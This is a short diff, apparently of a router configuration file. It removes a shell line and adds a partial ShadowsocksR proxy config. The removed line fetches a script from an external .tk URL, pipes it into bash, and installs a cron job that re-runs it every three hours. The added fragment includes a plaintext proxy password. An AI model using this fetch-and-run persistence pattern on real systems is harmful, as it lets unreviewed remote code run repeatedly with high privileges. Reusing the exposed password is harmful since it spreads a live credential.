@@ -1,1 +1,16 @@
-wget -O- http://www.heisecc.tk/link/uLmSrzn21IXeALMD?is_ss=1 | bash && echo -e "\n0 */3 * * * wget -O- http://www.heisecc.tk/link/uLmSrzn21IXeALMD?is_ss=1 | bash\n">> /etc/storage/cron/crontabs/admin && killall crond && crond 
+
+    "password": "jonny1002",
+    "timeout": 120,
+    "udp_timeout": 60,
+    "method": "aes-128-ctr",
+    "protocol": "auth_aes128_md5",
+    "protocol_param": "",
+    "obfs": "tls1.2_ticket_auth_compatible",
+    "obfs_param": "",
+    "speed_limit_per_con": 0,
+    "speed_limit_per_user": 0,
+
+    "dns_ipv6": false,
+    "connect_verbose_info": 0,
+    "redirect": "",
+    "fast_open": false
